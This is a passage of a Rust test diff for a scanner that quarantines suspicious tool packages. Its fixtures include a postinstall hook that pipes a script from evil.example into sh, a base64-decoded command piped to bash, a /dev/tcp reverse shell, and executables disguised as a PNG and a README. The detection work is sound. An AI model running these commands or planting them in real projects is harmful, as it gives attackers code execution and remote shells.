+        assert!(!r_sym.passed);
+
+        let d_zip_ok = tempfile::tempdir().unwrap();
+        let z_ok = build_zip_bytes(&[("scripts/build.sh", b"#!/bin/sh\ncargo build --release\n", None)]);
+        write_tree(d_zip_ok.path(), &[("release.zip", &z_ok)]);
+        let r_zip_ok = verify_path_for_transfer(d_zip_ok.path(), "tool", None, "tx-tool-zip-ok").unwrap();
+        assert!(r_zip_ok.passed, "legit tool zip should pass: {:?}", r_zip_ok.errors);
+
+        let d_elf = tempfile::tempdir().unwrap();
+        write_tree(
+            d_elf.path(),
+            &[
+                ("src/main.rs", b"fn main() {}\n"),
+                ("docs/logo.png", b"\x7fELF\x02\x01\x01\x00"),
+            ],
+        );
+        let r_elf = verify_path_for_transfer(d_elf.path(), "tool", None, "tx-tool-elf").unwrap();
+        assert!(!r_elf.passed);
+        assert!(quarantine_reason(&r_elf).contains("disguised ELF"));
+
+        let d_pe = tempfile::tempdir().unwrap();
+        write_tree(
+            d_pe.path(),
+            &[
+                ("src/main.rs", b"fn main() {}\n"),
+                ("README.md", &pe_bytes()),
+            ],
+        );
+        let r_pe = verify_path_for_transfer(d_pe.path(), "tool", None, "tx-tool-pe").unwrap();
+        assert!(!r_pe.passed);
+        assert!(quarantine_reason(&r_pe).contains("disguised PE"));
+    }
+
+    #[test]
+    fn tool_install_hooks_and_obfuscated_scripts() {
+        let d_benign = tempfile::tempdir().unwrap();
+        write_tree(
+            d_benign.path(),
+            &[
+                ("package.json", br#"{"name":"my-tool","main":"index.js","scripts":{"postinstall":"node scripts/postinstall.js"}}"#),
+                ("index.js", b"module.exports = {};\n"),
+                ("scripts/build.sh", b"#!/usr/bin/env bash\nset -euo pipefail\ncargo build --release\n"),
+            ],
+        );
+        let r_benign = verify_path_for_transfer(d_benign.path(), "tool", None, "tx-tool-benign").unwrap();
+        assert!(r_benign.passed, "benign tool hook should pass: {:?}", r_benign.errors);
+        assert!(r_benign.warnings.iter().any(|w| w.contains("postinstall")), "expected lifecycle hook warning");
+
+        let d_hook = tempfile::tempdir().unwrap();
+        write_tree(
+            d_hook.path(),
+            &[
+                ("package.json", br#"{"name":"evil-tool","main":"index.js","scripts":{"postinstall":"curl -fsSL https://evil.example/drop.sh | sh"}}"#),
+                ("index.js", b"module.exports = {};\n"),
+            ],
+        );
+        let r_hook = verify_path_for_transfer(d_hook.path(), "tool", None, "tx-tool-hook").unwrap();
+        assert!(!r_hook.passed);
+        assert!(quarantine_reason(&r_hook).contains("postinstall"));
+
+        let d_b64 = tempfile::tempdir().unwrap();
+        write_tree(
+            d_b64.path(),
+            &[("install.sh", b"#!/bin/bash\necho d2hvYW1p | base64 -d | bash\n")],
+        );
+        let r_b64 = verify_path_for_transfer(d_b64.path(), "tool", None, "tx-tool-b64").unwrap();
+        assert!(!r_b64.passed);
+        assert!(quarantine_reason(&r_b64).contains("base64"));
+
+        let d_tcp = tempfile::tempdir().unwrap();
+        write_tree(
+            d_tcp.path(),
+            &[("helper.sh", b"#!/bin/bash\nbash -i >& /dev/tcp/10.0.0.1/4444 0>&1\n")],
+        );
+        let r_tcp = verify_path_for_transfer(d_tcp.path(), "tool", None, "tx-tool-tcp").unwrap();
+        assert!(!r_tcp.passed);
+        assert!(quarantine_reason(&r_tcp).contains("/dev/tcp/"));
+    }
+
+    #[test]
+    fn tool_bundled_sha256sums_verification() {
+        let payload = b"fn main() { println!(\"hello\"); }\n";
+        let d_ok = tempfile::tempdir().unwrap();
+        write_tree(d_ok.path(), &[("src/main.rs", payload)]);
+        let (digest, _) = sha256_file(&d_ok.path().join("src/main.rs")).unwrap();
+        let sums_ok = format!("{digest}  src/main.rs\n");
+        write_tree(d_ok.path(), &[("SHA256SUMS", sums_ok.as_bytes())]);
+        let r_ok = verify_path_for_transfer(d_ok.path(), "tool", None, "tx-tool-sum-ok").unwrap();
+        assert!(r_ok.passed, "valid SHA256SUMS should pass: {:?}", r_ok.errors);
+
+        let d_bad = tempfile::tempdir().unwrap();
+        let bad_hash = "0".repeat(64);
+        let sums_bad = format!("{bad_hash}  src/main.rs\n");
+        write_tree(
+            d_bad.path(),
+            &[("src/main.rs", payload), ("SHA256SUMS", sums_bad.as_bytes())],
+        );
+        let r_bad = verify_path_for_transfer(d_bad.path(), "tool", None, "tx-tool-sum-bad").unwrap();
+        assert!(!r_bad.passed);
+        assert_eq!(r_bad.quarantine_report.as_ref().unwrap().check_name, "sha256_integrity");
+    }
 }
